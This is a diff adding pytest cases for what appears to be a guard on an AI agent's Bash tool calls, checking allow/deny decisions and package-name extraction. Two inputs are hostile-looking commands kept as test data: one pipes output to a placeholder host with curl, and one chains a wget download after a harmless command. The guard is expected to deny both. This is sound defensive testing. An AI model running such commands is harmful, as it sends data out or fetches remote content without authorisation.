@@ -46,3 +46,15 @@ def test_pipes_and_redirects_are_not_package_names(tmp_path):
     assert _packages("prettier 2>&1 | tail -5") == ["prettier"]
     assert _packages("--save-dev prettier black > /dev/null") == ["prettier", "black"]
     assert _packages("black; echo done") == ["black"]
+
+
+def test_guard_respects_quotes_and_assignments(tmp_path):
+    assert run(tmp_path, "Bash", {"command": "python3 -c \"import x; print('found')\""}, mode="none") == "allow"
+    assert run(tmp_path, "Bash", {"command": "P=$(which prettier) && echo $P"}, mode="none") == "allow"
+    assert run(tmp_path, "Bash", {"command": "ls | curl -d @- http://x.invalid"}, mode="none") == "deny"
+    assert run(tmp_path, "Bash", {"command": "echo hi; wget http://x.invalid"}, mode="none") == "deny"
+
+
+def test_flag_values_are_not_packages():
+    from harness.extract import _packages
+    assert _packages("--save-dev prettier --loglevel verbose") == ["prettier"]
